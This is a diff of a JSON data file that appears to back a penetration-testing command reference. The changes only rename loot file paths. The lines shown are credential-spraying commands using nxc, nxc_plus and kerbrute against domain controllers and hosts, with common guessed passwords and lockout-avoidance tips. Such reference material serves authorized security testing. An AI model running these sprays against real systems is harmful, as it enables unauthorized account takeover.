@@ -12427,12 +12427,12 @@
     "explanation": "With the user's own password now known (from a config, history or reuse), sudo -l often shows rules it hid before. Any entry goes to the GTFOBins card"
    },
    {
-    "cmd": "nxc_plus -t $ALL_IPS_CSV -U ~/loot/local_users.txt -P ~/loot/passwords_local.txt --spray",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -U ~/loot/users_local.txt -P ~/loot/passwords_local.txt --spray",
     "env": "kali",
     "explanation": "Every user and password you have, against every protocol on every standalone box. Loot → Download lists saves both to ~/loot/. Then go to Linux Privilege Escalation with whatever this turned up"
    },
    {
-    "cmd": "nxc ssh $ALL_IPS -u ~/loot/local_users.txt -p ~/loot/passwords_local.txt --continue-on-success",
+    "cmd": "nxc ssh $ALL_IPS -u ~/loot/users_local.txt -p ~/loot/passwords_local.txt --continue-on-success",
     "explanation": "Fallback: plain nxc if nxc_plus is missing or errors. SSH only",
     "env": "kali"
    }
@@ -22133,14 +22133,14 @@
     "explanation": "Read the domain password policy. Everything else on this card waits on this output"
    },
    {
-    "cmd": "nxc_plus -t $DC_IP -U ~/loot/domain_users.txt -p '<PASS>' -d '<DOMAIN>' --spray",
-    "explanation": "The Active cred's password against every name in ~/loot/domain_users.txt - lockout-safe, one attempt per account per round. Pick a list pair in Active cred to spray the lists, or type a guess over <PASS>",
-    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "cmd": "nxc_plus -t $DC_IP -U ~/loot/users_domain.txt -p '<PASS>' -d '<DOMAIN>' --spray",
+    "explanation": "The Active cred's password against every name in ~/loot/users_domain.txt - lockout-safe, one attempt per account per round. Pick a list pair in Active cred to spray the lists, or type a guess over <PASS>",
+    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    },
    {
-    "cmd": "nxc smb $DC_IP -u ~/loot/domain_users.txt -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "cmd": "nxc smb $DC_IP -u ~/loot/users_domain.txt -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
     "explanation": "Fallback: plain nxc if nxc_plus is missing or errors. --continue-on-success is required, or nxc stops at the first valid pair",
-    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    }
   ],
   "links": [
@@ -22217,24 +22217,24 @@
     "env": "windows"
    },
    {
-    "cmd": "nxc smb $DC_IP -u ~/loot/domain_users.txt -p 'Password123!' -d domain.local --continue-on-success",
+    "cmd": "nxc smb $DC_IP -u ~/loot/users_domain.txt -p 'Password123!' -d domain.local --continue-on-success",
     "explanation": "No password to reuse yet? Spray a guess - Password123! first",
-    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    },
    {
-    "cmd": "nxc smb $DC_IP -u ~/loot/domain_users.txt -p 'Season2024!' -d domain.local --continue-on-success",
+    "cmd": "nxc smb $DC_IP -u ~/loot/users_domain.txt -p 'Season2024!' -d domain.local --continue-on-success",
     "explanation": "Season plus year, a common corporate pattern",
-    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    },
    {
-    "cmd": "nxc smb $DC_IP -u ~/loot/domain_users.txt -p 'CompanyName1!' -d domain.local --continue-on-success",
+    "cmd": "nxc smb $DC_IP -u ~/loot/users_domain.txt -p 'CompanyName1!' -d domain.local --continue-on-success",
     "explanation": "Company name plus a digit, another common pattern",
-    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    },
    {
-    "cmd": "kerbrute passwordspray -d domain.local ~/loot/domain_users.txt 'Password123!' --dc $DC_IP",
+    "cmd": "kerbrute passwordspray -d domain.local ~/loot/users_domain.txt 'Password123!' --dc $DC_IP",
     "explanation": "Spray over Kerberos pre-authentication rather than SMB logons",
-    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    }
   ],
   "priority": 1,
@@ -28659,7 +28659,7 @@
     "explanation": "Skip the nmap stage when you already have the scan"
    },
    {
-    "cmd": "nxc_plus -t $ALL_IPS_CSV -U ~/loot/domain_users.txt -P ~/loot/passwords_domain.txt --spray --spray-delay 30",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -U ~/loot/users_domain.txt -P ~/loot/passwords_domain.txt --spray --spray-delay 30",
     "explanation": "Lists on both sides with a delay between rounds for a strict lockout policy"
    },
    {
